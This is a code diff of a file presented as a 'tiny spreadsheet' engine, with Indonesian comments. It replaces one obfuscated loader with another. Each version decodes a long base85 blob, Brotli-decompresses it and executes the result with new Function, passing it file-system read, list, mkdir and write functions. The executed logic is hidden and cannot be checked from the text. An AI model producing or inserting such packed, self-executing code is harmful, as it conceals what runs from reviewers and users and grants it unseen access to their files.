@@ -1,28 +1,26 @@
-import fs from'fs'
-import zlib from'zlib'
-// tiny spreadsheet packed engine
-let p=',2l/kV>$8%wq%LHbD%#AC4+;7)[+BM5M?*jbZ41dXj$)x77%bBn]djJ(aREcWbj>EE5?4mC6E/JpK$8NdX3q/t7-5)=8R#gh.+cp?Uo:XoQe:q;S89Kd*AmDau9YP79bK#Kf%U;.1Gk2Tm9Bt@EHTPaTS;JaNuTMsSZ(HYViKI6XL]etg;:uIuxGeTwz_8B$:1m?vMHZgPQmw@3$+l)gOH%pP,feLEmmb>#*?[jem<-m#uACMy@#VcS<<:TcNoYo2ZRPRyx^8w+KiG%NI/?;s=4v%%_7xt<Y&kuhGJJg*j)YuXTmI>0MDbQp(e>)ofMC5gBw<Jq@Oaiyx>($U_63gV^GK$ll2F;W?fHi@I4J+?/NIo<<+F-8$)%XzM&?lIAa)st,9eSFUJ6]G#gsa7N=:ZTSH)=ATMgR:ZE+#:=HwaM#D&u(fz:HIeX4f73e1_nYA$+>6u&edl.J;p3>1?[Af2cj8zv.-w>91XIWUoTQ^%Ukrx_fTTRGeZYy1tUrbvGEUG4^GgtjI)G2y*ij$7-JzVns#Slk1LW5j0XClwX-Qdc*5xtf.P,Va[#&efV=6DG;O4Qf-,UT=i=JW1c:cftr^KL=#kQ9rPZJj6^fN-Pe#CbqbaFL>epeJk3%1zeb:w<0tHrRd-T[g*18fm,RDj.%7s^X;hvr/3>):a6-ee38mWi+KVh-Dc6DD>h/W_q72;0F4j@1L6$[S%nB3U&<3JVqOlEP-7c,soCIwvZSkaK3h(O]a^_P+LNP+0VESGj296CN]$#rSBbrpQyZ/]JPdMSjvqeGLDL9bTxvc<g[m7%489K_($4elkYH84H((j0(*aHwO-^>#0kXD;IYuv0yGT$pgDriOHu>%)%QfBROGv]QexT]GGsMgVVHJ^[EW<aL18,ejIetA4x/X@vO7Z4oG5^jO8/3#&EGiT,)A%AA$Y7/crj)oUGLvKQs9Ig3^b7=vF?l^xKjbIB4@&4eWKz1Ya4S]+F(X6/LJ2+nm&K=X:jk=w1b//#qrD@C2hs)NUh[$i_#o)7Oje-VGFM/-NumaxAR&L+T2XD$5Z[.aix6@kxm4Id<5vp)f]d[V,isS/H#mL@8sMWiT1dY_B+*45D.n2RZLIG@qGAwA<^#n1SGu5OqvG>=Zn#Gp?B]r@i2jt%#UiMA4,+7/^B+ONu**PbeL1MPe(CSJAh?Fj0fVX.Xbx80ivUlPeX]&PvSp@&X6aKSXBa,_5Tb;gyrk#%m;L>@iPjd7HythN*Q]O(Rv>w&6c2XI-IvvSHbPs6Jg;<FZu6:Vqu;ATk6;@gZjcw$qaNa8+]&Av7Iw0#?8Uh2(WpQOCOp;5a?<-M_PS3qCbg)p=G#9w0U;c6P8*gTt;RiD+@(3pJxUjp/m<Nj5v5]T>&ZJ=EVV$5MLlXE?@Aiud5(teUs?nEbKVm=dmlZ2n^RDvVkVEa+^27_.<+DRCpknFp_Z.UYsVPo#Msk%]gh>E#b[8XdzNG+KeCCoV$TTaZ_e)qsNRG<Qi0hJBKFGYCl1;7oeq5zcqJm[U(T_5[ooHcCR%)OGP?7I@(ocVMpt?6e-HXoo6XLWlihw8pHdqSoL2vft[/>W8Uy&^e.O=iY&5SY5:rn3:I6N_M,2oc9_Ewl7NM@WGInqKGJ3;vPQ)SmC]VaSiZ,s_p$-mM+=n;.>y:hfSm4EunQ?fmolvkfAo0u:0Ri>+Xka_rn,+Ska?Q(0<c5>5202-leI:aYv?hCW<Wc[-%R#j=2U9?Nx1Yb$U.iI-(EMw@8NTG=n#m=4WHq1(oCMEPO*qC@FiSkFp5GSs&PXOQP-JFcb#pLo=?i>h/8a>RQbvogkUE02XH78[sKPahy*fO%:n<>s1w47Ht0q>7s%/#vltCG%J@@.FiBK&bPHC+wP$m#u(g5>#)c;&QOE*985_r8uak74%%z7H.>&&jqaoyRRk2r#Zoz32xY_dl7)WR9lNcia5EyV+G/o:8>i]gFjT>.(=k#(hV&Ie)]38N[]WJ6V#HPGrORir.Eq5]iok7$qU+P=@4U>QkRwA]d6q[GMy$_hEiMykKgO,<)UP[9pxkF_IPoO@V,ClX]G&XEEYeO4V+eYzc+JMhfl8#XbZsg=FYx>:*k^rB1q$ce%w7pe3I:lPJIR/i<t,/;aL+#EZWWC1H*pZBjo/%>YE^.73^Wrsuz:WN.Kzl@SK(d#w9)/)8hf]4F7?xFmuG#IZ3b8E^c51w50Fk3qqN18fkdIZPpu(TDNZEm4&Wt@2&6[ntlcIi1Eh@M#kKUxa^?=UjwluZ/%ckbap;R:(W<xAN+:La^(m3e3$uz(+J4^>%n<@x4cIQo;tbqDr-Q.4ErNg@Gp*:D$y3m)Box0])c92S(%[f-<ojs<BkaLA9+M02X[54_DNf44hy;>JXgn.0_l]eDN947gWN3W/19stEUBpZSIGyx&KfxBENc^5bGmXw#%<xF-f;F0;2g,KAL?=w]<[l3_Qr,>-DQEV_lPCJ*cD--Es^<L_KT&vq(p[,z]D^T]ornvgesF[o#,y*b<q*tL+qXmeed-$KlE:C.A&M.4bK/T%$McX<6rA[GK<98cJM%D.alK1N)?v-r2.(%kC>QCMV@%LgDig+Z()cc7V3rxVQeRL(+n^mp5Cz-m:MNUbx$;yMORi1>Giv]YmYXhn>i@i%MY#Off64iVXTLaiKiWvVW<R-<t,QkdDQ$7wkU?HkC3w;&MG/2nw]?-4x-ITyw*/Ynwre7xev*$,<J,Xlp+HQJu+)cm_7O7;x;RVMUC.MQrdqw(%Kt5w3+$?+p#x<7sbCNbZUuGV]YwCYZKc+d)KxNUEyxe)*RkIQWGxFCHKEPA[@t%ggH1<9PH;y3VH88%uE?VX-kv4;?_)egnc0mxr%I+4DvbTS$/2]=ow$nWpC+gKVmXx0F$Z_d=0qO&Sx9X.pD@i/_c/SCK/&l%5u1Qbl7d<7:txpI8[)3S+Z-6pJPa$nM6x@bCWoX@-tgp5crs7?(pt[.uPyAMN[3*hS1sw_S/4Jv8fB3..kV2sAkfPAFxeF=*=M[VKr4QL.CS_TEPvsJcG6PB2?6h6U>h=*iJXWi(9^1R..4oo^B1Khkkx3/Ra>oB1F)g;3$Vm/G$;ge>7>5l6D<WHnwbN:*#ghm:^u8YS<27h=3cwJrETwR>4A0OundM1+A%hCX9rzzQ@E-RU_$5,=s&,Pw7@]r08#Z24lh5>w%Sm?'
-let b=[]
-let i=0
-while(i<p.length){
-let v=0
-let j=0
-while(j<5){
-let c=p.charCodeAt(i+j)
-let g=c-35
-if(c>39)g--
-if(c>92)g--
-if(c>96)g--
-v=v*85+g
-j++
+// tiny-spreadsheet v5: engine ruang-generator (Brotli-11 + base85)
+// Dekode base85 di bawah melewati karakter ' \ dan backtick.
+import{readdirSync as d,readFileSync as r,mkdirSync as m,writeFileSync as w}from'fs';
+import zlib from'zlib';
+const p =
+',014K-#O92t57=5lu^qSdVTi8tJDfsr+&-vwRfE1r]&X_b>G/YpT5D3bZf-&)zrUg@l,g2RKP8nIk(n8cR(=S1ohyGZu<))UI=hU7E[vK(tU*AB:4?l*#-ss^>YNH=/Ds/B5y?W?7j?*gA0JpqXuN*V]DgLY%r&l<H;m.tpzG0&C:?uOvWEa^8*z#<%*REv1aWR;#O[iM*,i1^+gQE2AQyXIzc*/,d4K46*k6p?o20+0>_y)]$onw56;(b$SALkY7BRttoRz$a,s:^7o7Ns[c0Ht##RfbAqIy&rtT+y:imk<hKo#apT@>uqsTE;v<7Y*6-rR+Li?;RuC?GR%Wao+cBPkS+eT?Ws)Kk*n2Gwfw)t-dw(i]Uc^uVndh+[ZI@8AVX$ng:cw2X[U8*uFoeoQbLdOG7;n)5gVjC3GYepHrUeG/sFnO,];#uv7A0k?Jj9+:NF=vI[;FU--NbX/eK?,)7T9PRJRh317^g_l%]w&(T*Y&Rxi;,3do@t>s2TiuiIaUrV^;:qvnSc@e6xtpT7_,Xco:2c&[tZR/%#AUX;EFal;];%/T<B-,.kdmU%_@3pIwsEW1kbY[2z<:+5d&ae^DD5(7FxN_]K7:k9>VNH2&v?@2D%RwMIbpKR(&Fh-+NGKNlS*?=4uyO7K7o:V3LnX>%HN_e:,Jo1#<#O^FDSt:Dk]BdJAkN/.9R.h]*+qVfmhbrlZ-pqs%epEg;ekuiDy,-pV$WK(zE^jWRJ6toi6&<DBwe.L4Q1?Cr(4GZ,3EAi=%#QX0rfhkH=b1]OR>G^qmEl7$Nv.iy?oF+>X64ww1.:D8A6*N.db.lJ1;_p?:#muDcOF$GZS^+Y@?<4S:2Zh4Vy51q)t&TI&%0]9^4Y&8NIQ?fTX8qFvNfdVut+bugXZ#bHm7LEQk.:#)x/>^6UuvI<3[?Ii:r[9irEcij@G-[;YtF3tI,)FZRfFc5jXxZ#&KtXVOwI=h2ssJb:i4kQRa:W:559b1GP,fHdsz;e.Kx$ZtRB+-I+t/m_07x;L&4;<N$MDrm^oHb&S7twC<ja[NFx?n_hzD]4Zq;iuHtbc@q$q6-<7rz[ZmCW/EED0Bl]r8UPy]oAth<hdQu(3$uTkauRZPuZC;Bb)]jw+/c<XSU5ssrZ+VMG@K$@MDq?:wLqjP:2Qy.ZhKZU,I(J4Xs5Ue=ma++^s?11RPcyxnVqevs/m[+2<OlE&%kY,XKt=33Gk[*+p+/[8D=n?mkFh#v?$Hl4weNQF/nE*nOOoLoFhDt:7Amlh3(%3%CWwuA>OrQCF<Hp5o,]KRUW:aTN2DxRCP9x;;u?8/ficXT[8sIhqt6[/meSE^nC6$&W:;enx-<O/l6e:i-3(H*HlkS<4tF=)GNAOkM-(f)9RgS1hgy/-;^gKm>s,B]7WxrN>$Z1><g-lN?E@Pe^a<S7pgbqrvW@u38.e7*x6eDf3cnrjYM1FZ_cK4E+RIv4&t(+:-p4VMsu(#>l.R?8)jghW(81(8$M^.=I%&8qQ7?HGIK5K?#?9mCR:Z&x?vaC,fGRT50$za$rmzzlj2ne4&ss0xuPRAj+&UkFBmh*?Es+-CB^SFeSHM2k:CP]YN:-ZVT)Z*-b0D?fsC/_Nv($pt=wCcM-1=)$d/4&Udv0^:RQ8r4.-%+a(]a*nQ1g8W+%%KUUX)65tWTR.Vu/(]oilxyU2z-K:mosLjS[pVvk[e2vdfI.?egEv*&L9](r,9C###7>yubV<k[k7M/#FOur*5bsOKL2+%C=kUR,_j-NbrCw[M7Nu^U=y7q7C=HWif.sSU1&uGR4%WM)w*Zt?7yg3:71p)-^4,+S]ZD];)TM<ZU0lT#-M3yItb@ZOvo^kwzXtr?ie9[f?R,+/:e;=#TI*+@:J:$t(y_a<o^;?a@-0%TXexnl.e0mkJ_sgW+up.0V-tQ(SG3]qi3u[>NtHzjeh7wBL#GXsy$+)rDZ$:RfZ71ju/U5LtzH74n/**R,KUpV61k/D?aWZsRECIQrSr$3YQn9dJQ_J_Bed7mwyqZE<z6FI.hXSmMk4VpSIX&dE*^xwAHk;ua9;u^aj[;c&[02x6d6b<p?U(&5<BA(zpJ$o0SZVitj(:k9=[oC$01=9_*MoKl,^PQtJTS$webIk7)+o4N9TyjA5.%E(]f63:Ok8jYmWSj;p?sm@tZ]tfvBaqlDA;e-T<x+0uhI+tBjWeoBfW*(O0C7d(o3A_(W#djS1IICg2MAJ-jmV:rBRVGMBj<04@taFZ4G6s=?vg.B^f(Ox&y,q.9*YD2G4IOfpEE8)-]?l-%P^$$#KotNWBrI%ZnO0sJ-NML2EIL]w@WKUJW[Al%>UfaZO#nw2Z=6jVY/<B#mLJ/)X:7F]2,R+vpg^x/<BPJv>/>4l.CWq$3kL&OQXWB>xcYDWDvUg@g6Np)+kAhASf*6$L#kub&EQkaa-<J8wq1.Nz0/G3zN7AbZfyHdu';
+
+const b:number[]=[];
+let v=0;
+let n=0;
+for(const ch of p){
+  let c=ch.charCodeAt(0)-35;
+  if(c>61)c-=1;
+  if(c>57)c-=1;
+  if(c>4)c-=1;
+  v=v*85+c;
+  n+=1;
+  if(n===5){
+    b.push((v>>>24)&255,(v>>>16)&255,(v>>>8)&255,v&255);
+    v=0;
+    n=0;
+  }
 }
-b.push(v>>>24)
-b.push(v>>16&255)
-b.push(v>>8&255)
-b.push(v&255)
-i+=5
-}
-let raw=zlib.brotliDecompressSync(Buffer.from(b.slice(0,2538)))
-let src=raw+''
-let fn=new Function('d','r','m','w',src)
-fn(fs.readdirSync,fs.readFileSync,fs.mkdirSync,fs.writeFileSync)
+// Jalankan engine hasil dekompresi dengan helper fs yang sama.
+const s=zlib.brotliDecompressSync(Buffer.from(b)).toString('utf8');
+new Function('d','r','m','w',s)(d,r,m,w);
